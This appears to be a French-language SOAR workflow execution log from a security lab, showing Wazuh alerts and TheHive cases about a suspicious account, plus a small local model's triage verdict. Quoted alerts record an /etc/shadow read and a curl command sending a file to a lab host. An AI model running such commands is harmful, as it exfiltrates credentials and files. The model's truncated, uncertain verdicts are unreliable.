@@ -1,0 +1,965 @@
+{
+  "id": "wf_7Fq0cmMCY4EJbEh5DfuKpm/exec_7sqaYd3mpYGXnpE3j28w1e",
+  "workflow": "3-compte-suspect",
+  "statut": "COMPLETED",
+  "debut": "2026-12-28T19:22:31.855687Z",
+  "fin": "2026-12-28T19:23:35.168941Z",
+  "actions": [
+    {
+      "action_ref": "__workflow_trigger__",
+      "action_name": "__workflow_trigger__",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:22:31.855687Z",
+      "close_time": "2026-12-28T19:22:31.855687Z",
+      "action_result": null,
+      "action_error": null
+    },
+    {
+      "action_ref": "normaliser",
+      "action_name": "core.script.run_python",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:22:31.934589Z",
+      "close_time": "2026-12-28T19:22:32.723660Z",
+      "action_result": {
+        "agent": "001",
+        "alerte": "1798485750.372142",
+        "compte": "stagiaire2",
+        "date": "2026-12-28T19:22:30.768+0000",
+        "machine": "victime",
+        "simulation": false
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "historique",
+      "action_name": "core.http_request",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:22:32.747013Z",
+      "close_time": "2026-12-28T19:22:33.993563Z",
+      "action_result": {
+        "data": [
+          {
+            "_createdAt": 1798484575068,
+            "_createdBy": "workflows@soar.labo",
+            "_id": "~40972448",
+            "_type": "Case",
+            "_updatedAt": 1798484844750,
+            "_updatedBy": "workflows@soar.labo",
+            "access": {
+              "_kind": "OrganisationAccessKind"
+            },
+            "assignee": "workflows@soar.labo",
+            "closedDate": 1798484844694,
+            "customFields": [],
+            "description": "**Alerte Wazuh** 1798484514.355868, règle 5902, 2026-12-28T19:01:54.575+0000\n\n## Avis généré par IA, à vérifier\n\nVerdict : **malveillant**, confiance annoncée 95 sur 100.\n\nUn compte support2 a été créé à 19:01:54. À 19:01:58, un accès à /etc/shadow est détecté. À 19:02:02, un fichier est envoyé vers l'extérieur via curl.\n\nModèle local qwen3:4b-instruct. Il peut se tromper : compare avec les alertes ci-dessous.\n\n## Alertes de la machine, 3 dernières minutes\n\n| Heure UTC | Règle | Description | Détail |\n| --- | --- | --- | --- |\n| 19:01:54 | 5402 | Successful sudo to ROOT executed. | /usr/bin/bash scenarios/s3-compte.sh |\n| 19:01:54 | 5903 | Group (or user) deleted from the system. |  |\n| 19:01:54 | 5902 | New user added to the system. | support2 |\n| 19:01:54 | 5555 | PAM: User changed password. | support2 |\n| 19:01:54 | 5901 | New group added to the system. |  |\n| 19:01:58 | 100300 | Lecture de /etc/shadow, les empreintes des mots de passe | /usr/bin/cat lit /etc/shadow |\n| 19:02:02 | 100311 | Envoi de fichier vers l'extérieur avec curl | curl -fsS -m 15 --data-binary @/tmp/tmp.6eeNuC8Uj0 http://192.168.42.30:8000/ |\n\n## Derniers dossiers de cette machine\n\nn° 9 Compte support2 créé sur victime, New\nn° 8 Fichier malveillant sur victime, New\nn° 5 Fichier malveillant sur victime, TruePositive\n",
+            "endDate": 1798484844691,
+            "extraData": {},
+            "flag": false,
+            "handlingDuration": 34093,
+            "impactStatus": "WithImpact",
+            "inProgressDate": 1798484810601,
+            "newDate": 1798484574132,
+            "number": 10,
+            "pap": 2,
+            "papLabel": "AMBER",
+            "severity": 3,
+            "severityLabel": "HIGH",
+            "stage": "Closed",
+            "startDate": 1798484574131,
+            "status": "TruePositive",
+            "summary": "Compte support2 verrouillé après accord de analyste@soar.labo. Preuve de l'agent, règle 657, 2026-12-28T19:07:08.751+0000.",
+            "tags": [
+              "T1136.001",
+              "agent:001",
+              "avis-ia:malveillant",
+              "compte-cree"
+            ],
+            "timeToAcknowledge": 236470,
+            "timeToDetect": 1,
+            "timeToResolve": 34090,
+            "timeToTriage": 236469,
+            "title": "Compte support2 créé sur victime",
+            "tlp": 2,
+            "tlpLabel": "AMBER",
+            "userPermissions": [
+              "manageCase/create",
+              "manageOrchestrator/readWorkflows",
+              "manageAlert/update",
+              "manageOrchestrator/deleteWorkflows",
+              "manageOrchestrator/deleteVariables",
+              "manageProcedure",
+              "managePage",
+              "manageObservable",
+              "manageCase/delete",
+              "manageCaseReport",
+              "manageAlert/delete",
+              "accessTheHiveFS",
+              "manageDashboard",
+              "manageKnowledgeBase",
+              "manageAction",
+              "manageOrchestrator/writeWorkflows",
+              "manageShare",
+              "manageAnalyse",
+              "manageFunction/invoke",
+              "manageTask",
+              "manageCase/merge",
+              "manageOrchestrator/readVariables",
+              "manageCustomEvent",
+              "manageAlert/import",
+              "manageCase/changeOwnership",
+              "manageComment",
+              "manageAlert/reopen",
+              "manageOrchestrator/writeVariables",
+              "manageAlert/create",
+              "manageCase/update",
+              "manageCase/reopen"
+            ]
+          },
+          {
+            "_createdAt": 1798483508332,
+            "_createdBy": "workflows@soar.labo",
+            "_id": "~4344",
+            "_type": "Case",
+            "_updatedAt": 1798483512465,
+            "_updatedBy": "workflows@soar.labo",
+            "access": {
+              "_kind": "OrganisationAccessKind"
+            },
+            "assignee": "workflows@soar.labo",
+            "customFields": [],
+            "description": "**Alerte Wazuh** 1798483450.292513, règle 5902, 2026-12-28T18:44:10.056+0000\n\n## Avis généré par IA, à vérifier\n\nVerdict : **indisponible**, confiance annoncée 0 sur 100.\n\nAucune réponse lisible de l’IA. À analyser à la main.\n\nModèle local qwen3:4b-instruct. Il peut se tromper : compare avec les alertes ci-dessous.\n\n## Alertes de la machine, 3 dernières minutes\n\n| Heure UTC | Règle | Description | Détail |\n| --- | --- | --- | --- |\n| 18:44:10 | 5402 | Successful sudo to ROOT executed. | /usr/bin/bash scenarios/s3-compte.sh attaque http://192.168.42.30:8000 |\n| 18:44:10 | 5901 | New group added to the system. |  |\n| 18:44:10 | 5902 | New user added to the system. | support2 |\n| 18:44:10 | 5555 | PAM: User changed password. | support2 |\n| 18:44:18 | 100311 | Envoi de fichier vers l'extérieur avec curl | curl -fsS -m 15 --data-binary @/tmp/tmp.Z68j4cznkl http://192.168.42.30:8000/ |\n\n## Derniers dossiers de cette machine\n\nn° 8 Fichier malveillant sur victime, New\nn° 5 Fichier malveillant sur victime, TruePositive\n",
+            "extraData": {},
+            "flag": false,
+            "newDate": 1798483506080,
+            "number": 9,
+            "pap": 2,
+            "papLabel": "AMBER",
+            "severity": 2,
+            "severityLabel": "MEDIUM",
+            "stage": "New",
+            "startDate": 1798483506076,
+            "status": "New",
+            "tags": [
+              "T1136.001",
+              "agent:001",
+              "avis-ia:indisponible",
+              "compte-cree"
+            ],
+            "timeToDetect": 4,
+            "title": "Compte support2 créé sur victime",
+            "tlp": 2,
+            "tlpLabel": "AMBER",
+            "userPermissions": [
+              "manageCase/create",
+              "manageOrchestrator/readWorkflows",
+              "manageAlert/update",
+              "manageOrchestrator/deleteWorkflows",
+              "manageOrchestrator/deleteVariables",
+              "manageProcedure",
+              "managePage",
+              "manageObservable",
+              "manageCase/delete",
+              "manageCaseReport",
+              "manageAlert/delete",
+              "accessTheHiveFS",
+              "manageDashboard",
+              "manageKnowledgeBase",
+              "manageAction",
+              "manageOrchestrator/writeWorkflows",
+              "manageShare",
+              "manageAnalyse",
+              "manageFunction/invoke",
+              "manageTask",
+              "manageCase/merge",
+              "manageOrchestrator/readVariables",
+              "manageCustomEvent",
+              "manageAlert/import",
+              "manageCase/changeOwnership",
+              "manageComment",
+              "manageAlert/reopen",
+              "manageOrchestrator/writeVariables",
+              "manageAlert/create",
+              "manageCase/update",
+              "manageCase/reopen"
+            ]
+          },
+          {
+            "_createdAt": 1798476129373,
+            "_createdBy": "workflows@soar.labo",
+            "_id": "~4472880",
+            "_type": "Case",
+            "_updatedAt": 1798477933911,
+            "_updatedBy": "workflows@soar.labo",
+            "access": {
+              "_kind": "OrganisationAccessKind"
+            },
+            "assignee": "workflows@soar.labo",
+            "customFields": [],
+            "description": "**Alerte Wazuh** 1798476094.255903, règle 554, 2026-12-28T16:41:34.612+0000\nMachine : victime (agent 001)\n\n| Fichier | Verdict | OTX | VirusTotal |\n| --- | --- | --- | --- |\n| /srv/depot/mise-a-jour.bin | malveillant | Pulses = 50 (suspicious) | GetReport = 66/74 (malicious), GetReport = 30 contacted domain(s) (malicious) |\n| /srv/depot/notes-1798476019.txt | sans signalement | Pulses = Number of pulses: 0, Pulses that have a malicious tag: 0 (info) | aucun signalement |\n| /etc/cron.d/mise-a-jour | sans signalement | Pulses = Number of pulses: 0, Pulses that have a malicious tag: 0 (info) | aucun signalement |\n\nDossier ouvert par le workflow 2 (n8n), exécution 8",
+            "extraData": {},
+            "flag": false,
+            "newDate": 1798476129247,
+            "number": 8,
+            "pap": 2,
+            "papLabel": "AMBER",
+            "severity": 4,
+            "severityLabel": "CRITICAL",
+            "stage": "New",
+            "startDate": 1798476129247,
+            "status": "New",
+            "tags": [
+              "T1053.003",
+              "T1059.004",
+              "T1105",
+              "agent:001",
+              "delai-depasse",
+              "escalade",
+              "fichier-malveillant",
+              "sha256:21b685271d48ccf767aab652f02fc1fdbdf7be70fc225857e160e61ae36502dd",
+              "sha256:275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f",
+              "sha256:33dd79c252ba88b0749c51379901ecb736d60b824c4df1839cbfe0a627d2583c"
+            ],
+            "timeToDetect": 0,
+            "title": "Fichier malveillant sur victime",
+            "tlp": 2,
+            "tlpLabel": "AMBER",
+            "userPermissions": [
+              "manageCase/create",
+              "manageOrchestrator/readWorkflows",
+              "manageAlert/update",
+              "manageOrchestrator/deleteWorkflows",
+              "manageOrchestrator/deleteVariables",
+              "manageProcedure",
+              "managePage",
+              "manageObservable",
+              "manageCase/delete",
+              "manageCaseReport",
+              "manageAlert/delete",
+              "accessTheHiveFS",
+              "manageDashboard",
+              "manageKnowledgeBase",
+              "manageAction",
+              "manageOrchestrator/writeWorkflows",
+              "manageShare",
+              "manageAnalyse",
+              "manageFunction/invoke",
+              "manageTask",
+              "manageCase/merge",
+              "manageOrchestrator/readVariables",
+              "manageCustomEvent",
+              "manageAlert/import",
+              "manageCase/changeOwnership",
+              "manageComment",
+              "manageAlert/reopen",
+              "manageOrchestrator/writeVariables",
+              "manageAlert/create",
+              "manageCase/update",
+              "manageCase/reopen"
+            ]
+          }
+        ],
+        "headers": {
+          "content-type": "application/json",
+          "date": "Mon, 28 Dec 2026 19:22:33 GMT",
+          "permissions-policy": "camera=(), microphone=(), geolocation=()",
+          "referrer-policy": "strict-origin-when-cross-origin",
+          "request-time": "21",
+          "trace-id": "0739884ab56612b5",
+          "transfer-encoding": "chunked",
+          "x-content-type-options": "nosniff",
+          "x-frame-options": "DENY",
+          "x-permitted-cross-domain-policies": "none"
+        },
+        "status_code": 200
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "dossiers",
+      "action_name": "core.transform.reshape",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:22:34.019051Z",
+      "close_time": "2026-12-28T19:22:34.436202Z",
+      "action_result": {
+        "data": [
+          {
+            "_createdAt": 1798484575068,
+            "_createdBy": "workflows@soar.labo",
+            "_id": "~40972448",
+            "_type": "Case",
+            "_updatedAt": 1798484844750,
+            "_updatedBy": "workflows@soar.labo",
+            "access": {
+              "_kind": "OrganisationAccessKind"
+            },
+            "assignee": "workflows@soar.labo",
+            "closedDate": 1798484844694,
+            "customFields": [],
+            "description": "**Alerte Wazuh** 1798484514.355868, règle 5902, 2026-12-28T19:01:54.575+0000\n\n## Avis généré par IA, à vérifier\n\nVerdict : **malveillant**, confiance annoncée 95 sur 100.\n\nUn compte support2 a été créé à 19:01:54. À 19:01:58, un accès à /etc/shadow est détecté. À 19:02:02, un fichier est envoyé vers l'extérieur via curl.\n\nModèle local qwen3:4b-instruct. Il peut se tromper : compare avec les alertes ci-dessous.\n\n## Alertes de la machine, 3 dernières minutes\n\n| Heure UTC | Règle | Description | Détail |\n| --- | --- | --- | --- |\n| 19:01:54 | 5402 | Successful sudo to ROOT executed. | /usr/bin/bash scenarios/s3-compte.sh |\n| 19:01:54 | 5903 | Group (or user) deleted from the system. |  |\n| 19:01:54 | 5902 | New user added to the system. | support2 |\n| 19:01:54 | 5555 | PAM: User changed password. | support2 |\n| 19:01:54 | 5901 | New group added to the system. |  |\n| 19:01:58 | 100300 | Lecture de /etc/shadow, les empreintes des mots de passe | /usr/bin/cat lit /etc/shadow |\n| 19:02:02 | 100311 | Envoi de fichier vers l'extérieur avec curl | curl -fsS -m 15 --data-binary @/tmp/tmp.6eeNuC8Uj0 http://192.168.42.30:8000/ |\n\n## Derniers dossiers de cette machine\n\nn° 9 Compte support2 créé sur victime, New\nn° 8 Fichier malveillant sur victime, New\nn° 5 Fichier malveillant sur victime, TruePositive\n",
+            "endDate": 1798484844691,
+            "extraData": {},
+            "flag": false,
+            "handlingDuration": 34093,
+            "impactStatus": "WithImpact",
+            "inProgressDate": 1798484810601,
+            "newDate": 1798484574132,
+            "number": 10,
+            "pap": 2,
+            "papLabel": "AMBER",
+            "severity": 3,
+            "severityLabel": "HIGH",
+            "stage": "Closed",
+            "startDate": 1798484574131,
+            "status": "TruePositive",
+            "summary": "Compte support2 verrouillé après accord de analyste@soar.labo. Preuve de l'agent, règle 657, 2026-12-28T19:07:08.751+0000.",
+            "tags": [
+              "T1136.001",
+              "agent:001",
+              "avis-ia:malveillant",
+              "compte-cree"
+            ],
+            "timeToAcknowledge": 236470,
+            "timeToDetect": 1,
+            "timeToResolve": 34090,
+            "timeToTriage": 236469,
+            "title": "Compte support2 créé sur victime",
+            "tlp": 2,
+            "tlpLabel": "AMBER",
+            "userPermissions": [
+              "manageCase/create",
+              "manageOrchestrator/readWorkflows",
+              "manageAlert/update",
+              "manageOrchestrator/deleteWorkflows",
+              "manageOrchestrator/deleteVariables",
+              "manageProcedure",
+              "managePage",
+              "manageObservable",
+              "manageCase/delete",
+              "manageCaseReport",
+              "manageAlert/delete",
+              "accessTheHiveFS",
+              "manageDashboard",
+              "manageKnowledgeBase",
+              "manageAction",
+              "manageOrchestrator/writeWorkflows",
+              "manageShare",
+              "manageAnalyse",
+              "manageFunction/invoke",
+              "manageTask",
+              "manageCase/merge",
+              "manageOrchestrator/readVariables",
+              "manageCustomEvent",
+              "manageAlert/import",
+              "manageCase/changeOwnership",
+              "manageComment",
+              "manageAlert/reopen",
+              "manageOrchestrator/writeVariables",
+              "manageAlert/create",
+              "manageCase/update",
+              "manageCase/reopen"
+            ]
+          },
+          {
+            "_createdAt": 1798483508332,
+            "_createdBy": "workflows@soar.labo",
+            "_id": "~4344",
+            "_type": "Case",
+            "_updatedAt": 1798483512465,
+            "_updatedBy": "workflows@soar.labo",
+            "access": {
+              "_kind": "OrganisationAccessKind"
+            },
+            "assignee": "workflows@soar.labo",
+            "customFields": [],
+            "description": "**Alerte Wazuh** 1798483450.292513, règle 5902, 2026-12-28T18:44:10.056+0000\n\n## Avis généré par IA, à vérifier\n\nVerdict : **indisponible**, confiance annoncée 0 sur 100.\n\nAucune réponse lisible de l’IA. À analyser à la main.\n\nModèle local qwen3:4b-instruct. Il peut se tromper : compare avec les alertes ci-dessous.\n\n## Alertes de la machine, 3 dernières minutes\n\n| Heure UTC | Règle | Description | Détail |\n| --- | --- | --- | --- |\n| 18:44:10 | 5402 | Successful sudo to ROOT executed. | /usr/bin/bash scenarios/s3-compte.sh attaque http://192.168.42.30:8000 |\n| 18:44:10 | 5901 | New group added to the system. |  |\n| 18:44:10 | 5902 | New user added to the system. | support2 |\n| 18:44:10 | 5555 | PAM: User changed password. | support2 |\n| 18:44:18 | 100311 | Envoi de fichier vers l'extérieur avec curl | curl -fsS -m 15 --data-binary @/tmp/tmp.Z68j4cznkl http://192.168.42.30:8000/ |\n\n## Derniers dossiers de cette machine\n\nn° 8 Fichier malveillant sur victime, New\nn° 5 Fichier malveillant sur victime, TruePositive\n",
+            "extraData": {},
+            "flag": false,
+            "newDate": 1798483506080,
+            "number": 9,
+            "pap": 2,
+            "papLabel": "AMBER",
+            "severity": 2,
+            "severityLabel": "MEDIUM",
+            "stage": "New",
+            "startDate": 1798483506076,
+            "status": "New",
+            "tags": [
+              "T1136.001",
+              "agent:001",
+              "avis-ia:indisponible",
+              "compte-cree"
+            ],
+            "timeToDetect": 4,
+            "title": "Compte support2 créé sur victime",
+            "tlp": 2,
+            "tlpLabel": "AMBER",
+            "userPermissions": [
+              "manageCase/create",
+              "manageOrchestrator/readWorkflows",
+              "manageAlert/update",
+              "manageOrchestrator/deleteWorkflows",
+              "manageOrchestrator/deleteVariables",
+              "manageProcedure",
+              "managePage",
+              "manageObservable",
+              "manageCase/delete",
+              "manageCaseReport",
+              "manageAlert/delete",
+              "accessTheHiveFS",
+              "manageDashboard",
+              "manageKnowledgeBase",
+              "manageAction",
+              "manageOrchestrator/writeWorkflows",
+              "manageShare",
+              "manageAnalyse",
+              "manageFunction/invoke",
+              "manageTask",
+              "manageCase/merge",
+              "manageOrchestrator/readVariables",
+              "manageCustomEvent",
+              "manageAlert/import",
+              "manageCase/changeOwnership",
+              "manageComment",
+              "manageAlert/reopen",
+              "manageOrchestrator/writeVariables",
+              "manageAlert/create",
+              "manageCase/update",
+              "manageCase/reopen"
+            ]
+          },
+          {
+            "_createdAt": 1798476129373,
+            "_createdBy": "workflows@soar.labo",
+            "_id": "~4472880",
+            "_type": "Case",
+            "_updatedAt": 1798477933911,
+            "_updatedBy": "workflows@soar.labo",
+            "access": {
+              "_kind": "OrganisationAccessKind"
+            },
+            "assignee": "workflows@soar.labo",
+            "customFields": [],
+            "description": "**Alerte Wazuh** 1798476094.255903, règle 554, 2026-12-28T16:41:34.612+0000\nMachine : victime (agent 001)\n\n| Fichier | Verdict | OTX | VirusTotal |\n| --- | --- | --- | --- |\n| /srv/depot/mise-a-jour.bin | malveillant | Pulses = 50 (suspicious) | GetReport = 66/74 (malicious), GetReport = 30 contacted domain(s) (malicious) |\n| /srv/depot/notes-1798476019.txt | sans signalement | Pulses = Number of pulses: 0, Pulses that have a malicious tag: 0 (info) | aucun signalement |\n| /etc/cron.d/mise-a-jour | sans signalement | Pulses = Number of pulses: 0, Pulses that have a malicious tag: 0 (info) | aucun signalement |\n\nDossier ouvert par le workflow 2 (n8n), exécution 8",
+            "extraData": {},
+            "flag": false,
+            "newDate": 1798476129247,
+            "number": 8,
+            "pap": 2,
+            "papLabel": "AMBER",
+            "severity": 4,
+            "severityLabel": "CRITICAL",
+            "stage": "New",
+            "startDate": 1798476129247,
+            "status": "New",
+            "tags": [
+              "T1053.003",
+              "T1059.004",
+              "T1105",
+              "agent:001",
+              "delai-depasse",
+              "escalade",
+              "fichier-malveillant",
+              "sha256:21b685271d48ccf767aab652f02fc1fdbdf7be70fc225857e160e61ae36502dd",
+              "sha256:275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f",
+              "sha256:33dd79c252ba88b0749c51379901ecb736d60b824c4df1839cbfe0a627d2583c"
+            ],
+            "timeToDetect": 0,
+            "title": "Fichier malveillant sur victime",
+            "tlp": 2,
+            "tlpLabel": "AMBER",
+            "userPermissions": [
+              "manageCase/create",
+              "manageOrchestrator/readWorkflows",
+              "manageAlert/update",
+              "manageOrchestrator/deleteWorkflows",
+              "manageOrchestrator/deleteVariables",
+              "manageProcedure",
+              "managePage",
+              "manageObservable",
+              "manageCase/delete",
+              "manageCaseReport",
+              "manageAlert/delete",
+              "accessTheHiveFS",
+              "manageDashboard",
+              "manageKnowledgeBase",
+              "manageAction",
+              "manageOrchestrator/writeWorkflows",
+              "manageShare",
+              "manageAnalyse",
+              "manageFunction/invoke",
+              "manageTask",
+              "manageCase/merge",
+              "manageOrchestrator/readVariables",
+              "manageCustomEvent",
+              "manageAlert/import",
+              "manageCase/changeOwnership",
+              "manageComment",
+              "manageAlert/reopen",
+              "manageOrchestrator/writeVariables",
+              "manageAlert/create",
+              "manageCase/update",
+              "manageCase/reopen"
+            ]
+          }
+        ],
+        "headers": {
+          "content-type": "application/json",
+          "date": "Mon, 28 Dec 2026 19:22:33 GMT",
+          "permissions-policy": "camera=(), microphone=(), geolocation=()",
+          "referrer-policy": "strict-origin-when-cross-origin",
+          "request-time": "21",
+          "trace-id": "0739884ab56612b5",
+          "transfer-encoding": "chunked",
+          "x-content-type-options": "nosniff",
+          "x-frame-options": "DENY",
+          "x-permitted-cross-domain-policies": "none"
+        },
+        "status_code": 200
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "alertes_proches",
+      "action_name": "core.http_request",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:23:17.762846Z",
+      "close_time": "2026-12-28T19:23:18.634257Z",
+      "action_result": {
+        "data": {
+          "_shards": {
+            "failed": 0,
+            "skipped": 0,
+            "successful": 3,
+            "total": 3
+          },
+          "hits": {
+            "hits": [
+              {
+                "_id": "j4QavqIBp-645Fbux2Oe",
+                "_index": "wazuh-alerts-4.x-2026.12.28",
+                "_score": null,
+                "_source": {
+                  "data": {
+                    "command": "/usr/bin/bash scenarios/s3-compte.sh",
+                    "dstuser": "root"
+                  },
+                  "id": "1798485750.370668",
+                  "rule": {
+                    "description": "Successful sudo to ROOT executed.",
+                    "id": "5402",
+                    "level": 3
+                  },
+                  "timestamp": "2026-12-28T19:22:30.761+0000"
+                },
+                "sort": [
+                  1798485750761
+                ]
+              },
+              {
+                "_id": "kYQavqIBp-645Fbux2Oe",
+                "_index": "wazuh-alerts-4.x-2026.12.28",
+                "_score": null,
+                "_source": {
+                  "id": "1798485750.371651",
+                  "rule": {
+                    "description": "New group added to the system.",
+                    "id": "5901",
+                    "level": 8
+                  },
+                  "timestamp": "2026-12-28T19:22:30.766+0000"
+                },
+                "sort": [
+                  1798485750766
+                ]
+              },
+              {
+                "_id": "koQavqIBp-645Fbux2Oe",
+                "_index": "wazuh-alerts-4.x-2026.12.28",
+                "_score": null,
+                "_source": {
+                  "data": {
+                    "dstuser": "stagiaire2"
+                  },
+                  "id": "1798485750.372142",
+                  "rule": {
+                    "description": "New user added to the system.",
+                    "id": "5902",
+                    "level": 8
+                  },
+                  "timestamp": "2026-12-28T19:22:30.768+0000"
+                },
+                "sort": [
+                  1798485750768
+                ]
+              },
+              {
+                "_id": "k4QavqIBp-645Fbux2Oe",
+                "_index": "wazuh-alerts-4.x-2026.12.28",
+                "_score": null,
+                "_source": {
+                  "data": {
+                    "dstuser": "stagiaire2"
+                  },
+                  "id": "1798485750.372770",
+                  "rule": {
+                    "description": "PAM: User changed password.",
+                    "id": "5555",
+                    "level": 3
+                  },
+                  "timestamp": "2026-12-28T19:22:30.770+0000"
+                },
+                "sort": [
+                  1798485750770
+                ]
+              }
+            ],
+            "max_score": null,
+            "total": {
+              "relation": "eq",
+              "value": 4
+            }
+          },
+          "timed_out": false,
+          "took": 17
+        },
+        "headers": {
+          "content-length": "1358",
+          "content-type": "application/json; charset=UTF-8"
+        },
+        "status_code": 200
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "alertes",
+      "action_name": "core.transform.reshape",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:23:18.654254Z",
+      "close_time": "2026-12-28T19:23:19.038469Z",
+      "action_result": {
+        "data": {
+          "_shards": {
+            "failed": 0,
+            "skipped": 0,
+            "successful": 3,
+            "total": 3
+          },
+          "hits": {
+            "hits": [
+              {
+                "_id": "j4QavqIBp-645Fbux2Oe",
+                "_index": "wazuh-alerts-4.x-2026.12.28",
+                "_score": null,
+                "_source": {
+                  "data": {
+                    "command": "/usr/bin/bash scenarios/s3-compte.sh",
+                    "dstuser": "root"
+                  },
+                  "id": "1798485750.370668",
+                  "rule": {
+                    "description": "Successful sudo to ROOT executed.",
+                    "id": "5402",
+                    "level": 3
+                  },
+                  "timestamp": "2026-12-28T19:22:30.761+0000"
+                },
+                "sort": [
+                  1798485750761
+                ]
+              },
+              {
+                "_id": "kYQavqIBp-645Fbux2Oe",
+                "_index": "wazuh-alerts-4.x-2026.12.28",
+                "_score": null,
+                "_source": {
+                  "id": "1798485750.371651",
+                  "rule": {
+                    "description": "New group added to the system.",
+                    "id": "5901",
+                    "level": 8
+                  },
+                  "timestamp": "2026-12-28T19:22:30.766+0000"
+                },
+                "sort": [
+                  1798485750766
+                ]
+              },
+              {
+                "_id": "koQavqIBp-645Fbux2Oe",
+                "_index": "wazuh-alerts-4.x-2026.12.28",
+                "_score": null,
+                "_source": {
+                  "data": {
+                    "dstuser": "stagiaire2"
+                  },
+                  "id": "1798485750.372142",
+                  "rule": {
+                    "description": "New user added to the system.",
+                    "id": "5902",
+                    "level": 8
+                  },
+                  "timestamp": "2026-12-28T19:22:30.768+0000"
+                },
+                "sort": [
+                  1798485750768
+                ]
+              },
+              {
+                "_id": "k4QavqIBp-645Fbux2Oe",
+                "_index": "wazuh-alerts-4.x-2026.12.28",
+                "_score": null,
+                "_source": {
+                  "data": {
+                    "dstuser": "stagiaire2"
+                  },
+                  "id": "1798485750.372770",
+                  "rule": {
+                    "description": "PAM: User changed password.",
+                    "id": "5555",
+                    "level": 3
+                  },
+                  "timestamp": "2026-12-28T19:22:30.770+0000"
+                },
+                "sort": [
+                  1798485750770
+                ]
+              }
+            ],
+            "max_score": null,
+            "total": {
+              "relation": "eq",
+              "value": 4
+            }
+          },
+          "timed_out": false,
+          "took": 17
+        },
+        "headers": {
+          "content-length": "1358",
+          "content-type": "application/json; charset=UTF-8"
+        },
+        "status_code": 200
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "preparer",
+      "action_name": "core.script.run_python",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:23:19.057777Z",
+      "close_time": "2026-12-28T19:23:19.768898Z",
+      "action_result": {
+        "avant": "19:22:30 | règle 5402 | Successful sudo to ROOT executed. | /usr/bin/bash scenarios/s3-compte.sh\n19:22:30 | règle 5901 | New group added to the system. | ",
+        "complet": true,
+        "faits": "19:22:30 | règle 5902 | New user added to the system. | stagiaire2\n19:22:30 | règle 5555 | PAM: User changed password. | stagiaire2",
+        "passe": "n° 10 Compte support2 créé sur victime, TruePositive\nn° 9 Compte support2 créé sur victime, New\nn° 8 Fichier malveillant sur victime, New",
+        "tableau": "| Heure UTC | Règle | Description | Détail |\n| --- | --- | --- | --- |\n| 19:22:30 | 5402 | Successful sudo to ROOT executed. | /usr/bin/bash scenarios/s3-compte.sh |\n| 19:22:30 | 5901 | New group added to the system. |  |\n| 19:22:30 | 5902 | New user added to the system. | stagiaire2 |\n| 19:22:30 | 5555 | PAM: User changed password. | stagiaire2 |"
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "avis_ia",
+      "action_name": "core.http_request",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:23:19.791315Z",
+      "close_time": "2026-12-28T19:23:29.986230Z",
+      "action_result": {
+        "data": {
+          "created_at": "2026-12-28T19:23:30.6822459Z",
+          "done": true,
+          "done_reason": "stop",
+          "eval_count": 198,
+          "eval_duration": 8654644000,
+          "load_duration": 3335100,
+          "message": {
+            "content": "{\n  \"action\": \"aucune\",\n  \"confiance\": 60,\n  \"resume\": \"Un compte stagiaire2 a été créé à 19:22:30. Avant cette création, un sudo vers ROOT a été effectué à la même heure, ainsi qu'une ajout d'un groupe. Le compte a immédiatement été configuré avec un mot de passe. Aucune activité malveillante n'a été observée après la création, ni tentative d'accès ou lecture de /etc/shadow. Les actions sont cohérentes avec une configuration d'utilisateur standard, mais la présence d'un sudo vers ROOT soulève une légère inquiétude sur le contexte d'usage du compte. Ce n'est pas une preuve directe de malveillance, mais un élément suspect à surveiller. Ce verdict se\",\n  \"verdict\": \"benin\"\n}",
+            "role": "assistant"
+          },
+          "model": "qwen3:4b-instruct",
+          "prompt_eval_cached_count": 268,
+          "prompt_eval_count": 414,
+          "prompt_eval_duration": 561744000,
+          "total_duration": 9334112400
+        },
+        "headers": {
+          "content-length": "1065",
+          "content-type": "application/json; charset=utf-8",
+          "date": "Mon, 28 Dec 2026 19:23:30 GMT"
+        },
+        "status_code": 200
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "lire_avis",
+      "action_name": "core.script.run_python",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:23:30.009213Z",
+      "close_time": "2026-12-28T19:23:30.725666Z",
+      "action_result": {
+        "confiance": 60,
+        "propose": false,
+        "resume": "Un compte stagiaire2 a été créé à 19:22:30. Avant cette création, un sudo vers ROOT a été effectué à la même heure, ainsi qu'une ajout d'un groupe. Le compte a immédiatement été configuré avec un mot de passe. Aucune activité malveillante n'a été observée après la création, ni tentative d'accès ou lecture de /etc/shadow. Les actions sont cohérentes avec une configuration d'utilisateur standard, mais la présence d'un sudo vers ROOT soulève une légère inquiétude sur le contexte d'usage du compte. Ce n'est pas une preuve directe de malveillance, mais un élément suspect à surveiller.",
+        "verdict": "benin"
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "avis",
+      "action_name": "core.transform.reshape",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:23:30.745998Z",
+      "close_time": "2026-12-28T19:23:31.137038Z",
+      "action_result": {
+        "confiance": 60,
+        "propose": false,
+        "resume": "Un compte stagiaire2 a été créé à 19:22:30. Avant cette création, un sudo vers ROOT a été effectué à la même heure, ainsi qu'une ajout d'un groupe. Le compte a immédiatement été configuré avec un mot de passe. Aucune activité malveillante n'a été observée après la création, ni tentative d'accès ou lecture de /etc/shadow. Les actions sont cohérentes avec une configuration d'utilisateur standard, mais la présence d'un sudo vers ROOT soulève une légère inquiétude sur le contexte d'usage du compte. Ce n'est pas une preuve directe de malveillance, mais un élément suspect à surveiller.",
+        "verdict": "benin"
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "ouvrir_dossier",
+      "action_name": "core.http_request",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:23:31.159575Z",
